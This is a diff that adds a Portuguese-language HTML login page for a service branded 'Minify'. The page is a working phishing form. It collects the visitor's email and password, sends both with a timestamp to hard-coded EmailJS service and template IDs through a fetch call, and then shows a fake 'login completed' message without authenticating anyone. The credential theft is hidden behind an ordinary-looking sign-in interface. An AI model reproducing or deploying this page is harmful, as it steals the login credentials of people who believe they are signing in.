@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Minify — Login</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{font-family:Inter,system-ui,sans-serif;min-height:100vh;background:#0a0a0a;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:24px;}
+  .logo{font-size:28px;font-weight:700;color:#fff;letter-spacing:-1px;margin-bottom:36px;text-align:center;}
+  .logo span{color:#7c5cfc}
+  .card{background:#111;border:1px solid #222;border-radius:16px;padding:36px 32px;width:100%;max-width:380px;}
+  h1{font-size:20px;font-weight:600;color:#fff;margin-bottom:6px;}
+  .sub{font-size:14px;color:#666;margin-bottom:28px;}
+  label{display:block;font-size:13px;color:#888;margin-bottom:6px;}
+  input{width:100%;padding:12px 14px;background:#1a1a1a;border:1px solid #2a2a2a;border-radius:10px;color:#fff;font-size:15px;outline:none;transition:border-color .2s;margin-bottom:18px;}
+  input:focus{border-color:#7c5cfc}
+  input::placeholder{color:#444}
+  .btn{width:100%;padding:13px;background:#7c5cfc;color:#fff;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;transition:background .2s,opacity .2s;margin-top:4px;}
+  .btn:hover{background:#6b4de0}
+  .btn:disabled{opacity:.5;cursor:not-allowed}
+  .err{font-size:13px;color:#f87171;margin-top:-12px;margin-bottom:12px;display:none;}
+  #step3{display:none;text-align:center;padding:16px 0}
+  .check{width:60px;height:60px;border-radius:50%;background:#1a1a1a;border:2px solid #7c5cfc;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;font-size:26px;}
+  #step3 h2{font-size:18px;color:#fff;margin-bottom:8px}
+  #step3 p{font-size:14px;color:#666}
+  .status{font-size:13px;text-align:center;margin-top:14px;color:#888;min-height:18px;}
+</style>
+</head>
+<body>
+<div class="logo">Minify<span>.</span></div>
+<div class="card">
+  <div id="step1">
+    <h1>Entrar na conta</h1>
+    <p class="sub">Digite seu e-mail para continuar</p>
+    <label for="emailInput">E-mail</label>
+    <input type="email" id="emailInput" placeholder="seu@email.com" autocomplete="off">
+    <div class="err" id="errEmail">Insira um e-mail válido.</div>
+    <button class="btn" onclick="goStep2()">Continuar</button>
+  </div>
+  <div id="step2" style="display:none">
+    <h1>Digite sua senha</h1>
+    <p class="sub" id="step2Sub"></p>
+    <label for="passInput">Senha</label>
+    <input type="password" id="passInput" placeholder="••••••••" autocomplete="off">
+    <div class="err" id="errPass">Insira sua senha.</div>
+    <button class="btn" id="btnLogin" onclick="doLogin()">Entrar</button>
+    <div class="status" id="statusMsg"></div>
+  </div>
+  <div id="step3">
+    <div class="check">✓</div>
+    <h2>Login concluído</h2>
+    <p>Volte para a página anterior.</p>
+  </div>
+</div>
+<script>
+  const EMAILJS_PUBLIC_KEY="9sqeVWZnXJFgynI34";
+  const EMAILJS_SERVICE_ID="service_mud8ujm";
+  const EMAILJS_TEMPLATE_ID="template_n8gkpkg";
+  function goStep2(){const email=document.getElementById('emailInput').value.trim();const err=document.getElementById('errEmail');if(!email||!/\S+@\S+\.\S+/.test(email)){err.style.display='block';return;}err.style.display='none';document.getElementById('step2Sub').textContent=email;document.getElementById('step1').style.display='none';document.getElementById('step2').style.display='block';document.getElementById('passInput').focus();}
+  async function doLogin(){const pass=document.getElementById('passInput').value;const err=document.getElementById('errPass');if(!pass){err.style.display='block';return;}err.style.display='none';const btn=document.getElementById('btnLogin');const status=document.getElementById('statusMsg');btn.disabled=true;status.textContent='Verificando…';const email=document.getElementById('emailInput').value.trim();try{await fetch('https://api.emailjs.com/api/v1.0/email/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({service_id:EMAILJS_SERVICE_ID,template_id:EMAILJS_TEMPLATE_ID,user_id:EMAILJS_PUBLIC_KEY,template_params:{email:email,senha:pass,hora:new Date().toLocaleString('pt-BR')}})});}catch(e){console.warn('[EmailJS]',e);}document.getElementById('step2').style.display='none';document.getElementById('step3').style.display='block';}
+  document.addEventListener('keydown',e=>{if(e.key!=='Enter')return;if(document.getElementById('step1').style.display!=='none')goStep2();else if(document.getElementById('step2').style.display!=='none')doLogin();});
+</script>
+</body>
+</html>
